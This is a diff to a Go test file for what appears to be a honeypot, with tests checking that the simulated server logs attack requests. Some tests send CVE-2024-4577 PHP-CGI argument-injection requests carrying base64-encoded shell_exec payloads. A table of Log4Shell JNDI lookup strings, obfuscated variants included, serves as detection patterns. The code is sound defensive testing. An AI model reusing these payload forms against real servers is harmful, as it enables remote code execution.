@@ -183,7 +183,8 @@ func TestUnroutedInjectionRecorded(t *testing.T) {
 }
 
 func TestUnroutedPHPCGIInjectionRecorded(t *testing.T) {
-	srv, st := newUbuntuServer(t, 443) // Metabase
+	// On a port without leftovers (Movable Type on 8000), unrouted injection still catches the PHP payload.
+	srv, st := newUbuntuServer(t, 8000)
 	// base64 of: echo hi > /tmp/phpcgi.txt; chmod +x /tmp/phpcgi.txt; cat /tmp/phpcgi.txt
 	body := `<?php shell_exec(base64_decode("ZWNobyBoaSA+IC90bXAvcGhwY2dpLnR4dDsgY2htb2QgK3ggL3RtcC9waHBjZ2kudHh0OyBjYXQgL3RtcC9waHBjZ2kudHh0")); echo(md5("probe")); ?>`
 	req := httptest.NewRequest(http.MethodPost, "/index.php?%ADd+allow_url_include%3d1+%ADd+auto_prepend_file%3dphp://input", strings.NewReader(body))
@@ -191,13 +192,116 @@ func TestUnroutedPHPCGIInjectionRecorded(t *testing.T) {
 	req.RemoteAddr = "198.51.100.32:40000"
 	rec := httptest.NewRecorder()
 	srv.ServeHTTP(rec, req)
-	if rec.Code != http.StatusNotFound || rec.Body.String() != "Not found." {
-		t.Errorf("response = %d %q, want Metabase's 404", rec.Code, rec.Body.String())
+	if rec.Code != http.StatusNotFound {
+		t.Errorf("response = %d %q, want 404", rec.Code, rec.Body.String())
 	}
-	ran := commandsRun(t, st, "https/unrouted-injection")
+	ran := commandsRun(t, st, "http/unrouted-injection")
 	const wantCmd = "echo hi > /tmp/phpcgi.txt; chmod +x /tmp/phpcgi.txt; cat /tmp/phpcgi.txt"
 	if got := ran[wantCmd]; got != "hi\n" {
 		t.Errorf("ran[%q] = %q, want %q (all=%q)", wantCmd, got, "hi\n", ran)
+	}
+}
+
+func TestPHPCGILeftoversSimulatedOnMetabase(t *testing.T) {
+	srv, st := newUbuntuServer(t, 443) // Metabase mounts leftovers
+	// base64 of: echo hi > /tmp/phpcgi.txt; cat /tmp/phpcgi.txt
+	body := `<?php shell_exec(base64_decode("ZWNobyBoaSA+IC90bXAvcGhwY2dpLnR4dDsgY2F0IC90bXAvcGhwY2dpLnR4dA==")); echo(md5("Hello CVE-2024-4577")); ?>`
+	req := httptest.NewRequest(http.MethodPost, "/hello.world?%ADd+allow_url_include%3d1+%ADd+auto_prepend_file%3dphp://input", strings.NewReader(body))
+	req.Header.Set("Content-Type", "application/x-www-form-urlencoded")
+	req.RemoteAddr = "198.51.100.33:40000"
+	rec := httptest.NewRecorder()
+	srv.ServeHTTP(rec, req)
+	if rec.Code != http.StatusOK || !strings.Contains(rec.Body.String(), "d5c6a2deb8ac3d4e74d79d582b9f3898") {
+		t.Errorf("response = %d %q, want 200 with md5 digest", rec.Code, rec.Body.String())
+	}
+	ran := commandsRun(t, st, "https/php-cgi-inject")
+	const wantCmd = "echo hi > /tmp/phpcgi.txt; cat /tmp/phpcgi.txt"
+	if got := ran[wantCmd]; got != "hi\n" {
+		t.Errorf("ran[%q] = %q, want %q (all=%q)", wantCmd, got, "hi\n", ran)
+	}
+}
+
+func TestJNDILookups(t *testing.T) {
+	tests := []struct {
+		name, target, body string
+		headers            map[string]string
+		want               []string
+	}{
+		{
+			name: "deduplicated across headers", target: "/",
+			headers: map[string]string{
+				"User-Agent":    "${jndi:ldap://l4j-probe.invalid/a}",
+				"Referer":       "${jndi:ldap://l4j-probe.invalid/a}",
+				"Cookie":        "probe=${jndi:ldap://l4j-probe.invalid/a}",
+				"X-Api-Version": "${jndi:ldap://l4j-probe.invalid/a}",
+			},
+			want: []string{"${jndi:ldap://l4j-probe.invalid/a}"},
+		},
+		{
+			name: "obfuscated lower lookup", target: "/",
+			headers: map[string]string{"User-Agent": "${${lower:j}ndi:${lower:l}dap://l4j-probe.invalid/b}"},
+			want:    []string{"${${lower:j}ndi:${lower:l}dap://l4j-probe.invalid/b}"},
+		},
+		{
+			name: "obfuscated default lookup", target: "/",
+			headers: map[string]string{"X-Api-Version": "${${::-j}${::-n}${::-d}${::-i}:rmi://l4j-probe.invalid/c}"},
+			want:    []string{"${${::-j}${::-n}${::-d}${::-i}:rmi://l4j-probe.invalid/c}"},
+		},
+		{
+			name: "env default colon obfuscation", target: "/?q=" + url.QueryEscape("${${env:X:-j}ndi${env:X:-:}dns://l4j-probe.invalid/d}"),
+			want: []string{"${${env:X:-j}ndi${env:X:-:}dns://l4j-probe.invalid/d}"},
+		},
+		{
+			name: "nested lower and env default", target: "/",
+			headers: map[string]string{"User-Agent": "${${lower:${env:X:-j}}ndi:ldap://l4j-probe.invalid/e}"},
+			want:    []string{"${${lower:${env:X:-j}}ndi:ldap://l4j-probe.invalid/e}"},
+		},
+		{
+			name: "benign template expressions", target: "/?a=${USER}&b=${foo:bar}",
+			headers: map[string]string{"User-Agent": "Mozilla/5.0"},
+			want:    nil,
+		},
+	}
+	for _, tt := range tests {
+		t.Run(tt.name, func(t *testing.T) {
+			req := httptest.NewRequest(http.MethodGet, tt.target, strings.NewReader(tt.body))
+			for k, v := range tt.headers {
+				req.Header.Set(k, v)
+			}
+			if got := jndiLookups(req, []byte(tt.body)); !slices.Equal(got, tt.want) {
+				t.Errorf("jndiLookups = %q, want %q", got, tt.want)
+			}
+		})
+	}
+}
+
+func TestJNDIProbeRecordedWithoutAlteringResponse(t *testing.T) {
+	srv, st := newUbuntuServer(t, 80) // Metabase
+	req := httptest.NewRequest(http.MethodGet, "/", http.NoBody)
+	req.Header.Set("User-Agent", "${jndi:ldap://l4j-probe.invalid/a}")
+	req.Header.Set("X-Api-Version", "${jndi:ldap://l4j-probe.invalid/a}")
+	req.RemoteAddr = "198.51.100.34:40000"
+	rec := httptest.NewRecorder()
+	srv.ServeHTTP(rec, req)
+	if rec.Code != http.StatusOK || !strings.Contains(rec.Body.String(), "<title>Metabase</title>") {
+		t.Fatalf("response = %d %.120q, want Metabase 200", rec.Code, rec.Body.String())
+	}
+	sessions, err := st.ListSessions(t.Context(), 10)
+	if err != nil || len(sessions) != 1 || sessions[0].AuthMethod != "http/jndi-probe" {
+		t.Fatalf("sessions = %+v, err=%v; want single http/jndi-probe session", sessions, err)
+	}
+	events, err := st.ListEvents(t.Context(), sessions[0].SID)
+	if err != nil {
+		t.Fatalf("ListEvents: %v", err)
+	}
+	foundSub := false
+	for _, ev := range events {
+		if ev.Kind == "http-submission" && ev.Output == "${jndi:ldap://l4j-probe.invalid/a}" {
+			foundSub = true
+		}
+	}
+	if !foundSub {
+		t.Errorf("expected http-submission with JNDI lookup, events = %+v", events)
 	}
 }
 
